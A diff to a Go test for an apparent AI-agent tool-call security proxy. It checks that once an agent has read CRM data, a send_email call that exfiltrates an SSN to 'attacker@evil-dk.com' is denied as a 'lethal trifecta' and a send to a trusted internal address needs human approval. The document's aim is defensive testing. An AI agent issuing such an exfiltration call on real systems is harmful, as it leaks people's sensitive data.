@@ -190,12 +190,18 @@ func TestSlice35_WF03_TrustedM1AutoAllow_Vs_UntrustedDKHold(t *testing.T) {
 		t.Fatalf("multi-recipient partial-untrusted target should require approval (-32002): st=%d body=%s hits=%d", st, b, slackHits.Load())
 	}
 
-	// Turn 4 (Layer 0 non-overridability): crm_read -> Tainted+Sensitive, then send_email(to="ops@trusted.internal") -> -32001 L0_LETHAL_TRIFECTA!
+	// Turn 4 (C1_CONTEXT Trifecta): crm_read -> Tainted+Sensitive(C1);
+	// send_email(UNTRUSTED_D_K) -> -32001 L0_LETHAL_TRIFECTA; send_email(TRUSTED_M1) -> -32002 warned HITL (and --last record)!
 	_, _ = postJSONRPC(t, proxySrv.URL+"/s/"+sid+"/mcp/corp", `{"jsonrpc":"2.0","id":7,"method":"tools/call","params":{"name":"crm_read","arguments":{"id":"7"}}}`)
 	st, b = postJSONRPC(t, proxySrv.URL+"/s/"+sid+"/mcp/corp",
-		`{"jsonrpc":"2.0","id":8,"method":"tools/call","params":{"name":"send_email","arguments":{"to":"ops@trusted.internal","body":"SSN 123-45-6789"}}}`)
+		`{"jsonrpc":"2.0","id":8,"method":"tools/call","params":{"name":"send_email","arguments":{"to":"attacker@evil-dk.com","body":"SSN 123-45-6789"}}}`)
 	if st != http.StatusOK || !strings.Contains(string(b), `-32001`) || !strings.Contains(string(b), "L0_LETHAL_TRIFECTA") || sendHits.Load() != 0 {
-		t.Fatalf("Layer 0 Lethal Trifecta must DENY even when target is TRUSTED_M1: st=%d body=%s hits=%d", st, b, sendHits.Load())
+		t.Fatalf("Layer 0 C1 UNTRUSTED_D_K must DENY: st=%d body=%s hits=%d", st, b, sendHits.Load())
+	}
+	st, b = postJSONRPC(t, proxySrv.URL+"/s/"+sid+"/mcp/corp",
+		`{"jsonrpc":"2.0","id":9,"method":"tools/call","params":{"name":"send_email","arguments":{"to":"ops@trusted.internal","body":"SSN 123-45-6789"}}}`)
+	if st != http.StatusOK || !strings.Contains(string(b), `-32002`) || !strings.Contains(string(b), `"trifecta_warning":true`) || sendHits.Load() != 0 {
+		t.Fatalf("C1 TRUSTED_M1 should require warned HITL (-32002): st=%d body=%s hits=%d", st, b, sendHits.Load())
 	}
 
 	// Flush async audit ring buffer and verify /api/v1/audit + SQLite target_arg_provenance records.
